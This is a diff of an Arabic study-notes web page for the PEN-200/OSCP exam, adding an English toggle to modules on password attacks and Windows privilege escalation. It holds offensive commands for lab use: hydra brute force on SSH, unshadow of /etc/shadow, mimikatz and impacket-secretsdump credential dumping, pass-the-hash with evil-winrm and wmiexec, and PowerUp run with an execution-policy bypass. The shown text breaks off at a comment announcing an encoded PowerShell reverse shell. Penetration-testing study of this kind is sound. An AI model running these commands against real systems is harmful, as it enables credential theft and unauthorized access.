@@ -1,9 +1,11 @@
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<!DOCTYPE html>
+
+<html dir="rtl" lang="ar">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>ملاحظات نوري · PEN-200 / OSCP</title>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title data-i18n="ui.title">ملاحظات نوري · PEN-200 / OSCP</title>
 <style>
   :root{
     --bg:#0d1117; --bg2:#121820; --panel:#161b22; --panel2:#1c232d;
@@ -148,204 +150,185 @@
     .overlay.show{display:block;position:fixed;inset:0;background:rgba(0,0,0,.5);z-index:35}
     h1{font-size:1.5rem}
   }
+
+  /* Language toggle */
+  .brand{display:flex;flex-direction:column;gap:6px}
+  .brand .brand-row{display:flex;align-items:center;justify-content:space-between;gap:8px}
+  .lang-toggle{
+    align-self:flex-start;margin-top:8px;
+    font-family:var(--mono);font-size:.78rem;font-weight:700;
+    background:var(--bg2);color:var(--accent);border:1px solid var(--border);
+    border-radius:6px;padding:4px 10px;cursor:pointer;letter-spacing:.5px;
+  }
+  .lang-toggle:hover{border-color:var(--accent2);background:var(--panel2)}
+  html[dir=ltr] body{line-height:1.7}
+  html[dir=ltr] .subnav a{padding:5px 18px 5px 42px}
+  html[dir=rtl] .subnav a{padding:5px 42px 5px 18px}
+  /* Keep code LTR in both languages */
+  .cmd, code, pre{direction:ltr!important;unicode-bidi:embed}
+  html[dir=ltr] .cmd .copy{right:8px;left:auto}
+  html[dir=rtl] .cmd .copy{right:8px;left:auto}
 </style>
 </head>
 <body>
-<button class="menu-btn" onclick="toggleNav()">☰ الموديولات</button>
+<button class="menu-btn" data-i18n="ui.modules" onclick="toggleNav()">☰ الموديولات</button>
 <div class="overlay" id="overlay" onclick="toggleNav()"></div>
-
 <div class="layout">
-  <!-- ================= SIDEBAR ================= -->
-  <aside class="sidebar" id="sidebar">
-    <div class="brand">
-      <div class="logo">PEN-200 / OSCP</div>
-      <div class="sub">ملاحظات نوري · مذاكرة مركّزة للامتحان</div>
-    </div>
-    <ul class="navlist" id="navlist">
-      <!-- filled by JS -->
-    </ul>
-  </aside>
-
-  <!-- ================= CONTENT ================= -->
-  <main class="content" id="content">
-
-    <!-- ---------- MODULE 16 ---------- -->
-    <section class="section active" id="m16">
-      <h1><span class="mnum">16 ·</span> Password Attacks · هجمات الباسورد</h1>
-      <p class="lead">خلاصة مركّزة: كيف تفرّق بين عوائل هجمات الباسورد، تكسر الهاشات بـ hashcat، وتدخل بالهاش مباشرة في ويندوز (Pass-the-Hash).</p>
-
-      <!-- 1 -->
-      <h2 id="m16-idea">1 · الفكرة العامة</h2>
-      <p>هجمات الباسورد تنقسم إلى <strong>3 عوائل</strong> لا بد أن تفرّق بينها، لأن لكل عائلة أدواتها وظروفها ومخاطرها. الخطأ الشائع أن تخلط بينها، فتضيّع وقتًا أو تقفل حسابًا في الامتحان.</p>
-      <div class="box tip">
-        <span class="tag">القاعدة الذهبية</span>
-        عالج الـ<code>hash</code> أوفلاين (offline) <strong>قبل</strong> أي هجوم أونلاين، لأن الأونلاين يقفل الحساب (lockout) أو يوقفك ويكشفك.
-      </div>
-
-      <!-- 2 -->
-      <h2 id="m16-families">2 · العوائل الثلاث لهجمات الباسورد</h2>
-
-      <h3>أ) هجمات الشبكة أو الأونلاين (Network / Online)</h3>
-      <p>تجريب كلمات سر على <strong>خدمة شغّالة</strong> مثل SSH, RDP, FTP, SMB, HTTP. هذا النوع <strong>بطيء، صاخب (noisy)، وخطر lockout</strong>.</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">hydra</span> <span class="tok-flag">-L</span> users.txt <span class="tok-flag">-P</span> wordlist <span class="tok-str">ssh://$target</span> <span class="tok-flag">-t</span> 4</code></pre></div>
-      <p><code>-t 4</code> يقلّل عدد المحاولات المتوازية حتى <strong>تتجنّب القفل</strong>.</p>
-
-      <h3>ب) كسر الباسورد أوفلاين (Password Cracking)</h3>
-      <p>تمسك الـ<code>hash</code> وتكسره على <strong>جهازك أنت</strong>، أسرع بكثير وأهدأ (لا يلمس الخدمة). الأدوات: <span class="pill">hashcat</span><span class="pill">john</span></p>
-
-      <h3>ج) بناء الـ wordlists</h3>
-      <p>نص المعركة قائمة كلمات ذكية. <code>cewl</code> يبني قائمة من كلمات الموقع نفسه:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">cewl</span> <span class="tok-flag">-w</span> wordlist.txt <span class="tok-flag">-d</span> 3 <span class="tok-flag">-m</span> 5 <span class="tok-str">http://$target/</span></code></pre></div>
-      <p><code>-d</code> عمق الزحف، <code>-m</code> أقل طول للكلمة.</p>
-
-      <!-- 3 -->
-      <h2 id="m16-hashcat">3 · Password Cracking بـ hashcat</h2>
-      <ol>
-        <li><strong>حدّد نوع الهاش</strong>، وهو الأهم: غلط النوع يعني أنه لا ينكسر أبدًا.
-          <div class="tablewrap"><table>
-            <thead><tr><th>الوضع</th><th>النوع</th><th>ملاحظة</th></tr></thead>
-            <tbody>
-              <tr><td><code>-m 0</code></td><td>MD5</td><td>—</td></tr>
-              <tr><td><code>-m 1000</code></td><td>NTLM</td><td>هاش ويندوز</td></tr>
-              <tr><td><code>-m 1800</code></td><td>sha512crypt</td><td>لينكس <code>$6$</code></td></tr>
-              <tr><td><code>-m 5600</code></td><td>NetNTLMv2</td><td>من الشبكة أو relay</td></tr>
-            </tbody>
-          </table></div>
-        </li>
-        <li><strong>وضع الهجوم (attack mode):</strong> <code>-a 0</code> wordlist · <code>-a 3</code> brute-force / mask.</li>
-        <li><strong>شغّله مع rules</strong> لتوليد تنويعات.</li>
-      </ol>
-      <p>الأمر النموذجي:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">hashcat</span> <span class="tok-flag">-m</span> 1000 <span class="tok-flag">-a</span> 0 hashes.txt /usr/share/wordlists/rockyou.txt <span class="tok-flag">-r</span> /usr/share/hashcat/rules/best64.rule</code></pre></div>
-      <div class="box tip">
-        <span class="tag">best64.rule</span>
-        يولّد تنويعات ذكية للكلمة (<code>Password</code> → <code>P@ssw0rd</code>)، فيكبّر فرص الكسر دون أن تكبّر الـwordlist.
-      </div>
-      <p><strong>لمعرفة نوع الهاش:</strong> <code>hashid</code> أو <code>hash-identifier</code>، ومن <strong>شكل الهاش نفسه والبادئة (prefix)</strong>.</p>
-
-      <!-- 4 -->
-      <h2 id="m16-linux">4 · هاشات لينكس</h2>
-      <p>تعرف النوع من <strong>بادئة</strong> السطر في <code>/etc/shadow</code>:</p>
-      <div class="tablewrap"><table>
-        <thead><tr><th>البادئة</th><th>النوع</th><th>hashcat</th><th>ملاحظة</th></tr></thead>
-        <tbody>
-          <tr><td><code>$6$</code></td><td>sha512crypt</td><td><code>-m 1800</code></td><td>الأشيع</td></tr>
-          <tr><td><code>$5$</code></td><td>sha256crypt</td><td><code>-m 7400</code></td><td>—</td></tr>
-          <tr><td><code>$1$</code></td><td>md5crypt</td><td><code>-m 500</code></td><td>قديم</td></tr>
-          <tr><td><code>$y$</code> / <code>$2b$</code></td><td>yescrypt / bcrypt</td><td>—</td><td>أصعب بكثير</td></tr>
-        </tbody>
-      </table></div>
-      <p>دمج <code>passwd</code> + <code>shadow</code>:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">unshadow</span> /etc/passwd /etc/shadow &gt; crack.txt</code></pre></div>
-      <div class="box tip">
-        <span class="tag">متى تستخدم unshadow</span>
-        أصلًا لـ <code>john</code>. الـ<code>hashcat</code> يكسر من <code>shadow</code> مباشرة، لكن <code>unshadow</code> يفيد لأنه <strong>يربط المستخدم بالهاش</strong>، فتعرف هاش أي مستخدم كسرت.
-      </div>
-
-      <!-- 5 -->
-      <h2 id="m16-windows">5 · هجمات ويندوز و Pass-the-Hash</h2>
-      <div class="box danger">
-        <span class="tag">أهم فكرة في الموديول</span>
-        لا يلزم أن تكسر الباسورد حتى تدخل، <strong>الهاش يكفي</strong> (Pass-the-Hash).
-      </div>
-      <h3>استخراج NTLM</h3>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># محلياً على الجهاز (mimikatz)</span>
+<!-- ================= SIDEBAR ================= -->
+<aside class="sidebar" id="sidebar">
+<div class="brand">
+<div class="logo">PEN-200 / OSCP</div>
+<div class="sub" data-i18n="ui.brand_sub">ملاحظات نوري · مذاكرة مركّزة للامتحان</div><button aria-label="Switch language" class="lang-toggle" id="langToggle" title="AR / EN" type="button">EN</button>
+</div>
+<ul class="navlist" id="navlist">
+<!-- filled by JS -->
+</ul>
+</aside>
+<!-- ================= CONTENT ================= -->
+<main class="content" id="content">
+<!-- ---------- MODULE 16 ---------- -->
+<section class="section active" id="m16">
+<h1 data-i18n="m16.el0" data-i18n-html="1"><span class="mnum">16 ·</span> Password Attacks · هجمات الباسورد</h1>
+<p class="lead" data-i18n="m16.el1" data-i18n-html="1">خلاصة مركّزة: كيف تفرّق بين عوائل هجمات الباسورد، تكسر الهاشات بـ hashcat، وتدخل بالهاش مباشرة في ويندوز (Pass-the-Hash).</p>
+<!-- 1 -->
+<h2 data-i18n="m16.el2" data-i18n-html="1" id="m16-idea">1 · الفكرة العامة</h2>
+<p data-i18n="m16.el3" data-i18n-html="1">هجمات الباسورد تنقسم إلى <strong>3 عوائل</strong> لا بد أن تفرّق بينها، لأن لكل عائلة أدواتها وظروفها ومخاطرها. الخطأ الشائع أن تخلط بينها، فتضيّع وقتًا أو تقفل حسابًا في الامتحان.</p>
+<div class="box tip" data-i18n="m16.box4" data-i18n-html="1"><span class="tag">القاعدة الذهبية</span>
+        عالج الـ<code>hash</code> أوفلاين (offline) <strong>قبل</strong> أي هجوم أونلاين، لأن الأونلاين يقفل الحساب (lockout) أو يوقفك ويكشفك.</div>
+<!-- 2 -->
+<h2 data-i18n="m16.el5" data-i18n-html="1" id="m16-families">2 · العوائل الثلاث لهجمات الباسورد</h2>
+<h3 data-i18n="m16.el6" data-i18n-html="1">أ) هجمات الشبكة أو الأونلاين (Network / Online)</h3>
+<p data-i18n="m16.el7" data-i18n-html="1">تجريب كلمات سر على <strong>خدمة شغّالة</strong> مثل SSH, RDP, FTP, SMB, HTTP. هذا النوع <strong>بطيء، صاخب (noisy)، وخطر lockout</strong>.</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">hydra</span> <span class="tok-flag">-L</span> users.txt <span class="tok-flag">-P</span> wordlist <span class="tok-str">ssh://$target</span> <span class="tok-flag">-t</span> 4</code></pre></div>
+<p data-i18n="m16.el8" data-i18n-html="1"><code>-t 4</code> يقلّل عدد المحاولات المتوازية حتى <strong>تتجنّب القفل</strong>.</p>
+<h3 data-i18n="m16.el9" data-i18n-html="1">ب) كسر الباسورد أوفلاين (Password Cracking)</h3>
+<p data-i18n="m16.el10" data-i18n-html="1">تمسك الـ<code>hash</code> وتكسره على <strong>جهازك أنت</strong>، أسرع بكثير وأهدأ (لا يلمس الخدمة). الأدوات: <span class="pill">hashcat</span><span class="pill">john</span></p>
+<h3 data-i18n="m16.el11" data-i18n-html="1">ج) بناء الـ wordlists</h3>
+<p data-i18n="m16.el12" data-i18n-html="1">نص المعركة قائمة كلمات ذكية. <code>cewl</code> يبني قائمة من كلمات الموقع نفسه:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">cewl</span> <span class="tok-flag">-w</span> wordlist.txt <span class="tok-flag">-d</span> 3 <span class="tok-flag">-m</span> 5 <span class="tok-str">http://$target/</span></code></pre></div>
+<p data-i18n="m16.el13" data-i18n-html="1"><code>-d</code> عمق الزحف، <code>-m</code> أقل طول للكلمة.</p>
+<!-- 3 -->
+<h2 data-i18n="m16.el14" data-i18n-html="1" id="m16-hashcat">3 · Password Cracking بـ hashcat</h2>
+<ol>
+<li><span data-i18n="m16.li_intro15" data-i18n-html="1"><strong>حدّد نوع الهاش</strong>، وهو الأهم: غلط النوع يعني أنه لا ينكسر أبدًا.</span><div class="tablewrap"><table>
+<thead><tr><th data-i18n="m16.cell16" data-i18n-html="1">الوضع</th><th data-i18n="m16.cell17" data-i18n-html="1">النوع</th><th data-i18n="m16.cell18" data-i18n-html="1">ملاحظة</th></tr></thead>
+<tbody>
+<tr><td><code>-m 0</code></td><td>MD5</td><td>—</td></tr>
+<tr><td><code>-m 1000</code></td><td>NTLM</td><td data-i18n="m16.cell19" data-i18n-html="1">هاش ويندوز</td></tr>
+<tr><td><code>-m 1800</code></td><td>sha512crypt</td><td data-i18n="m16.cell20" data-i18n-html="1">لينكس <code>$6$</code></td></tr>
+<tr><td><code>-m 5600</code></td><td>NetNTLMv2</td><td data-i18n="m16.cell21" data-i18n-html="1">من الشبكة أو relay</td></tr>
+</tbody>
+</table></div>
+</li>
+<li data-i18n="m16.li22" data-i18n-html="1"><strong>وضع الهجوم (attack mode):</strong> <code>-a 0</code> wordlist · <code>-a 3</code> brute-force / mask.</li>
+<li data-i18n="m16.li23" data-i18n-html="1"><strong>شغّله مع rules</strong> لتوليد تنويعات.</li>
+</ol>
+<p data-i18n="m16.el24" data-i18n-html="1">الأمر النموذجي:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">hashcat</span> <span class="tok-flag">-m</span> 1000 <span class="tok-flag">-a</span> 0 hashes.txt /usr/share/wordlists/rockyou.txt <span class="tok-flag">-r</span> /usr/share/hashcat/rules/best64.rule</code></pre></div>
+<div class="box tip" data-i18n="m16.box25" data-i18n-html="1"><span class="tag">best64.rule</span>
+        يولّد تنويعات ذكية للكلمة (<code>Password</code> → <code>P@ssw0rd</code>)، فيكبّر فرص الكسر دون أن تكبّر الـwordlist.</div>
+<p data-i18n="m16.el26" data-i18n-html="1"><strong>لمعرفة نوع الهاش:</strong> <code>hashid</code> أو <code>hash-identifier</code>، ومن <strong>شكل الهاش نفسه والبادئة (prefix)</strong>.</p>
+<!-- 4 -->
+<h2 data-i18n="m16.el27" data-i18n-html="1" id="m16-linux">4 · هاشات لينكس</h2>
+<p data-i18n="m16.el28" data-i18n-html="1">تعرف النوع من <strong>بادئة</strong> السطر في <code>/etc/shadow</code>:</p>
+<div class="tablewrap"><table>
+<thead><tr><th data-i18n="m16.cell29" data-i18n-html="1">البادئة</th><th data-i18n="m16.cell30" data-i18n-html="1">النوع</th><th>hashcat</th><th data-i18n="m16.cell31" data-i18n-html="1">ملاحظة</th></tr></thead>
+<tbody>
+<tr><td><code>$6$</code></td><td>sha512crypt</td><td><code>-m 1800</code></td><td data-i18n="m16.cell32" data-i18n-html="1">الأشيع</td></tr>
+<tr><td><code>$5$</code></td><td>sha256crypt</td><td><code>-m 7400</code></td><td>—</td></tr>
+<tr><td><code>$1$</code></td><td>md5crypt</td><td><code>-m 500</code></td><td data-i18n="m16.cell33" data-i18n-html="1">قديم</td></tr>
+<tr><td><code>$y$</code> / <code>$2b$</code></td><td>yescrypt / bcrypt</td><td>—</td><td data-i18n="m16.cell34" data-i18n-html="1">أصعب بكثير</td></tr>
+</tbody>
+</table></div>
+<p data-i18n="m16.el35" data-i18n-html="1">دمج <code>passwd</code> + <code>shadow</code>:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">unshadow</span> /etc/passwd /etc/shadow &gt; crack.txt</code></pre></div>
+<div class="box tip" data-i18n="m16.box36" data-i18n-html="1"><span class="tag">متى تستخدم unshadow</span>
+        أصلًا لـ <code>john</code>. الـ<code>hashcat</code> يكسر من <code>shadow</code> مباشرة، لكن <code>unshadow</code> يفيد لأنه <strong>يربط المستخدم بالهاش</strong>، فتعرف هاش أي مستخدم كسرت.</div>
+<!-- 5 -->
+<h2 data-i18n="m16.el37" data-i18n-html="1" id="m16-windows">5 · هجمات ويندوز و Pass-the-Hash</h2>
+<div class="box danger" data-i18n="m16.box38" data-i18n-html="1"><span class="tag">أهم فكرة في الموديول</span>
+        لا يلزم أن تكسر الباسورد حتى تدخل، <strong>الهاش يكفي</strong> (Pass-the-Hash).</div>
+<h3 data-i18n="m16.el39" data-i18n-html="1">استخراج NTLM</h3>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmt"># محلياً على الجهاز (mimikatz)</span>
 <span class="tok-cmd">sekurlsa::logonpasswords</span>
 
 <span class="tok-cmt"># عن بُعد</span>
 <span class="tok-cmd">impacket-secretsdump</span> <span class="tok-var">$user</span>:<span class="tok-var">$pass</span>@<span class="tok-var">$ip</span></code></pre></div>
-      <p>شكل هاش NTLM: <code>LMhash:NThash</code>، والمهم جزء <strong>NT</strong>.</p>
-      <h3>Pass-the-Hash</h3>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">evil-winrm</span> <span class="tok-flag">-i</span> <span class="tok-var">$ip</span> <span class="tok-flag">-u</span> <span class="tok-var">$user</span> <span class="tok-flag">-H</span> <span class="tok-var">$hash</span>
+<p data-i18n="m16.el40" data-i18n-html="1">شكل هاش NTLM: <code>LMhash:NThash</code>، والمهم جزء <strong>NT</strong>.</p>
+<h3>Pass-the-Hash</h3>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">evil-winrm</span> <span class="tok-flag">-i</span> <span class="tok-var">$ip</span> <span class="tok-flag">-u</span> <span class="tok-var">$user</span> <span class="tok-flag">-H</span> <span class="tok-var">$hash</span>
 
 <span class="tok-cmd">impacket-wmiexec</span> <span class="tok-flag">-hashes</span> :<span class="tok-var">$hash</span> Administrator@<span class="tok-var">$ip</span></code></pre></div>
-      <p>لاحظ الفراغ قبل النقطتين <code>:$hash</code>، لأن جزء <strong>LM غالبًا غير مهم</strong> فنتركه فارغًا.</p>
-      <div class="box warn">
-        <span class="tag">تنبيه NetNTLMv2</span>
-        <strong>NetNTLMv2 لا ينفع معه PtH</strong>، فلا بد أن تكسره بـ <code>hashcat -m 5600</code> أو تعمل <code>relay</code>.
-      </div>
-
-      <!-- 6 -->
-      <h2 id="m16-exam">6 · نقاط الامتحان والخلاصة</h2>
-      <div class="box tip">
-        <span class="tag">المسار السريع</span>
-        امسك الهاش ← لو <strong>NTLM</strong> استخدمه مباشرة (PtH) ← لو <strong>crypt / NetNTLMv2</strong> اكسره بـ <code>hashcat</code>.
-      </div>
-      <ul>
-        <li><strong>الدخول بالهاش مباشرة أسرع من الكسر</strong>، لأن أغلب أدوات <code>impacket</code> و<code>evil-winrm</code> تدعم الهاش، ويمكنك كسره لاحقًا إذا احتجت.</li>
-        <li>الكسر خيار <strong>احتياطي</strong> إذا احتجت الباسورد نفسه (مثلًا لإعادة استخدامه، password reuse).</li>
-        <li><strong>عالج offline قبل online</strong> دائمًا: تتجنّب القفل والضجيج.</li>
-      </ul>
-      <div class="tablewrap"><table>
-        <thead><tr><th>عندك</th><th>الإجراء</th></tr></thead>
-        <tbody>
-          <tr><td>NTLM hash</td><td>PtH مباشرة (<code>evil-winrm -H</code> / <code>wmiexec -hashes</code>)</td></tr>
-          <tr><td>NetNTLMv2</td><td><code>hashcat -m 5600</code> أو relay</td></tr>
-          <tr><td>لينكس <code>$6$</code></td><td><code>hashcat -m 1800</code> + rockyou + best64</td></tr>
-          <tr><td>تريد الباسورد الأصلي</td><td>اكسره (reuse على خدمات أخرى)</td></tr>
-        </tbody>
-      </table></div>
-
-      <footer>
-        <p>playbook نوري: <a href="https://nufe.app" target="_blank" rel="noopener">nufe.app</a></p>
-        <p style="color:var(--dim)">PEN-200 / OSCP study notes · الموديولان 16 و 17 متاحان · باقي الموديولات قريبًا.</p>
-      </footer>
-    </section>
-
-
-    <!-- ---------- MODULE 17 ---------- -->
-    <section class="section" id="m17">
-      <h1><span class="mnum">17 ·</span> Windows Privilege Escalation · تصعيد صلاحيات ويندوز</h1>
-      <p class="lead">خلاصة مركّزة: كيف ترفع صلاحيتك من مستخدم عادي إلى SYSTEM على ويندوز، بترتيب عملي يبدأ بالتعداد وينتهي بـKernel Exploits كحل أخير.</p>
-
-      <!-- 1 Enumeration -->
-      <h2 id="m17-enum">1 · Enumeration · التعداد</h2>
-      <p>أول خطوة بعد أي شِل: اعرف <strong>من أنت، وماذا تملك، وما إصدار النظام</strong>. بدون تعداد واضح تضيّع وقتًا على مسارات خاطئة.</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">whoami</span> <span class="tok-flag">/all</span>     <span class="tok-cmt"># المجموعات + الصلاحيات (SeImpersonate, SeBackup, ...)</span>
+<p data-i18n="m16.el41" data-i18n-html="1">لاحظ الفراغ قبل النقطتين <code>:$hash</code>، لأن جزء <strong>LM غالبًا غير مهم</strong> فنتركه فارغًا.</p>
+<div class="box warn" data-i18n="m16.box42" data-i18n-html="1"><span class="tag">تنبيه NetNTLMv2</span>
+<strong>NetNTLMv2 لا ينفع معه PtH</strong>، فلا بد أن تكسره بـ <code>hashcat -m 5600</code> أو تعمل <code>relay</code>.</div>
+<!-- 6 -->
+<h2 data-i18n="m16.el43" data-i18n-html="1" id="m16-exam">6 · نقاط الامتحان والخلاصة</h2>
+<div class="box tip" data-i18n="m16.box44" data-i18n-html="1"><span class="tag">المسار السريع</span>
+        امسك الهاش ← لو <strong>NTLM</strong> استخدمه مباشرة (PtH) ← لو <strong>crypt / NetNTLMv2</strong> اكسره بـ <code>hashcat</code>.</div>
+<ul>
+<li data-i18n="m16.li45" data-i18n-html="1"><strong>الدخول بالهاش مباشرة أسرع من الكسر</strong>، لأن أغلب أدوات <code>impacket</code> و<code>evil-winrm</code> تدعم الهاش، ويمكنك كسره لاحقًا إذا احتجت.</li>
+<li data-i18n="m16.li46" data-i18n-html="1">الكسر خيار <strong>احتياطي</strong> إذا احتجت الباسورد نفسه (مثلًا لإعادة استخدامه، password reuse).</li>
+<li data-i18n="m16.li47" data-i18n-html="1"><strong>عالج offline قبل online</strong> دائمًا: تتجنّب القفل والضجيج.</li>
+</ul>
+<div class="tablewrap"><table>
+<thead><tr><th data-i18n="m16.cell48" data-i18n-html="1">عندك</th><th data-i18n="m16.cell49" data-i18n-html="1">الإجراء</th></tr></thead>
+<tbody>
+<tr><td>NTLM hash</td><td data-i18n="m16.cell50" data-i18n-html="1">PtH مباشرة (<code>evil-winrm -H</code> / <code>wmiexec -hashes</code>)</td></tr>
+<tr><td>NetNTLMv2</td><td data-i18n="m16.cell51" data-i18n-html="1"><code>hashcat -m 5600</code> أو relay</td></tr>
+<tr><td data-i18n="m16.cell52" data-i18n-html="1">لينكس <code>$6$</code></td><td><code>hashcat -m 1800</code> + rockyou + best64</td></tr>
+<tr><td data-i18n="m16.cell53" data-i18n-html="1">تريد الباسورد الأصلي</td><td data-i18n="m16.cell54" data-i18n-html="1">اكسره (reuse على خدمات أخرى)</td></tr>
+</tbody>
+</table></div>
+<footer>
+<p data-i18n="ui.footer_playbook" data-i18n-html="1">playbook نوري: <a href="https://nufe.app" rel="noopener" target="_blank">nufe.app</a></p>
+<p data-i18n="ui.footer_note" data-i18n-html="1" style="color:var(--dim)">PEN-200 / OSCP study notes · الموديولان 16 و 17 متاحان · باقي الموديولات قريبًا.</p>
+</footer>
+</section>
+<!-- ---------- MODULE 17 ---------- -->
+<section class="section" id="m17">
+<h1 data-i18n="m17.el55" data-i18n-html="1"><span class="mnum">17 ·</span> Windows Privilege Escalation · تصعيد صلاحيات ويندوز</h1>
+<p class="lead" data-i18n="m17.el56" data-i18n-html="1">خلاصة مركّزة: كيف ترفع صلاحيتك من مستخدم عادي إلى SYSTEM على ويندوز، بترتيب عملي يبدأ بالتعداد وينتهي بـKernel Exploits كحل أخير.</p>
+<!-- 1 Enumeration -->
+<h2 data-i18n="m17.el57" data-i18n-html="1" id="m17-enum">1 · Enumeration · التعداد</h2>
+<p data-i18n="m17.el58" data-i18n-html="1">أول خطوة بعد أي شِل: اعرف <strong>من أنت، وماذا تملك، وما إصدار النظام</strong>. بدون تعداد واضح تضيّع وقتًا على مسارات خاطئة.</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">whoami</span> <span class="tok-flag">/all</span>     <span class="tok-cmt"># المجموعات + الصلاحيات (SeImpersonate, SeBackup, ...)</span>
 <span class="tok-cmd">whoami</span> <span class="tok-flag">/priv</span>    <span class="tok-cmt"># الصلاحيات فقط — الأهم في البداية</span>
 <span class="tok-cmd">systeminfo</span>      <span class="tok-cmt"># الإصدار، الـbuild، والـhotfixes (لـkernel exploits)</span></code></pre></div>
-      <div class="box tip">
-        <span class="tag">لماذا whoami /priv؟</span>
-        يظهر ما تستطيع فعله. موارد مثل <span class="pill">LOLBAS</span><span class="pill">Priv2Admin</span><span class="pill">HackTricks Windows Privileges</span> توضّح كيف تستغل كل صلاحية.
-      </div>
-      <p>أدوات التعداد الآلي تختصر العمل:</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">winPEAS.exe</span>
+<div class="box tip" data-i18n="m17.box59" data-i18n-html="1"><span class="tag">لماذا whoami /priv؟</span> يظهر ما تستطيع فعله. <strong>مصادر:</strong> <a href="https://lolbas-project.github.io/" rel="noopener" target="_blank">LOLBAS</a>، <a href="https://github.com/gtworek/Priv2Admin" rel="noopener" target="_blank">Priv2Admin</a>، <a href="https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens" rel="noopener" target="_blank">HackTricks Windows Privileges</a> توضّح كيف تستغل كل صلاحية.</div>
+<p data-i18n="m17.el60" data-i18n-html="1">أدوات التعداد الآلي تختصر العمل:</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">نسخ</button><pre><code><span class="tok-cmd">winPEAS.exe</span>
 <span class="tok-cmd">powershell</span> <span class="tok-flag">-ep</span> bypass <span class="tok-flag">;</span> . .\PowerUp.ps1 <span class="tok-flag">;</span> <span class="tok-cmd">Invoke-AllChecks</span>
 <span class="tok-cmd">SharpUp.exe</span>
 <span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uwcqv</span> *</code></pre></div>
-      <p>ابحث أيضًا عن بيانات محفوظة (انظر القسم 5).</p>
-
-      <!-- 2 Potato -->
-      <h2 id="m17-potato">2 · SeImpersonate / Potato family</h2>
-      <p>عائلة Potato تعمل إذا كانت <code>SeImpersonatePrivilege</code> أو <code>SeAssignPrimaryTokenPrivilege</code> مفعّلة. الفكرة: سرقة أو انتحال توكن SYSTEM.</p>
-      <div class="box tip">
-        <span class="tag">مرجع الـbuild</span>
-        <code>9600</code> = 2012R2 · <code>14393</code> = Server 2016 · <code>17763</code> = Server 2019
-      </div>
-      <div class="tablewrap"><table>
-        <thead><tr><th>الأداة</th><th>الشرط</th><th>العلم</th></tr></thead>
-        <tbody>
-          <tr><td><code>PrintSpoofer</code></td><td>build ≥ 14393 + spooler شغّال</td><td><code>-c</code></td></tr>
-          <tr><td><code>GodPotato</code></td><td>build ≥ 9600 + .NET 4.8</td><td><code>-cmd</code></td></tr>
-          <tr><td><code>JuicyPotato</code></td><td>build &lt; 17763</td><td><code>-p</code></td></tr>
-          <tr><td><code>RoguePotato</code></td><td>build ≥ 17763 (يحتاج socat على 135)</td><td><code>-e</code></td></tr>
-          <tr><td><code>SweetPotato</code></td><td>أي نسخة (تقنية تلقائية)</td><td><code>-p</code></td></tr>
-          <tr><td><code>EfsPotato</code></td><td>build ≥ 17763 (عمليًا من 2016+)</td><td>positional</td></tr>
-          <tr><td><code>HotPotato</code></td><td>قديم &lt; 2016</td><td><code>-cmd</code></td></tr>
-        </tbody>
-      </table></div>
-      <h3>قرار Server 2019 / 2022 (build ≥ 17763)</h3>
-      <ol>
-        <li><strong>PrintSpoofer أولًا</strong> إذا كانت خدمة Print Spooler شغّالة — أنظف وأسرع.</li>
-        <li><strong>GodPotato</strong> إذا الـspooler مقفّل (شائع على DC بعد PrintNightmare) وفيه .NET — الأكثر موثوقية من 2012R2 إلى 2022؛ ابدأ به إذا احتَرت.</li>
-        <li><strong>RoguePotato</strong> احتياطي؛ يحتاج redirector بـsocat على بورت 135 من كالي.</li>
-      </ol>
-      <div class="box warn">
-        <span class="tag">القرار ليس الـbuild وحده</span>
-        انظر أيضًا <strong>أي خدمة متاحة</strong> على الجهاز.
-      </div>
-      <p>أمثلة أوامر (payload الـPowerShell يُحوَّل إلى UTF-16LE base64 لـ<code>-enc</code>):</p>
-      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># PS reverse shell → UTF-16LE base64 لـ -enc (إلزامي)</span>
+<p data-i18n="m17.el61" data-i18n-html="1">ابحث أيضًا عن بيانات محفوظة (انظر القسم 5).</p>
+<!-- 2 Potato -->
+<h2 data-i18n="m17.el62" data-i18n-html="1" id="m17-potato">2 · SeImpersonate / Potato family</h2>
+<p data-i18n="m17.el63" data-i18n-html="1">عائلة Potato تعمل إذا كانت <code>SeImpersonatePrivilege</code> أو <code>SeAssignPrimaryTokenPrivilege</code> مفعّلة. الفكرة: سرقة أو انتحال توكن SYSTEM.</p>
+<div class="box tip" data-i18n="m17.box64" data-i18n-html="1"><span class="tag">مرجع الـbuild</span>
+<code>9600</code> = 2012R2 · <code>14393</code> = Server 2016 · <code>17763</code> = Server 2019</div>
+<div class="tablewrap"><table>
+<thead><tr><th data-i18n="m17.cell65" data-i18n-html="1">الأداة</th><th data-i18n="m17.cell66" data-i18n-html="1">الشرط</th><th data-i18n="m17.cell67" data-i18n-html="1">العلم</th></tr></thead>
+<tbody>
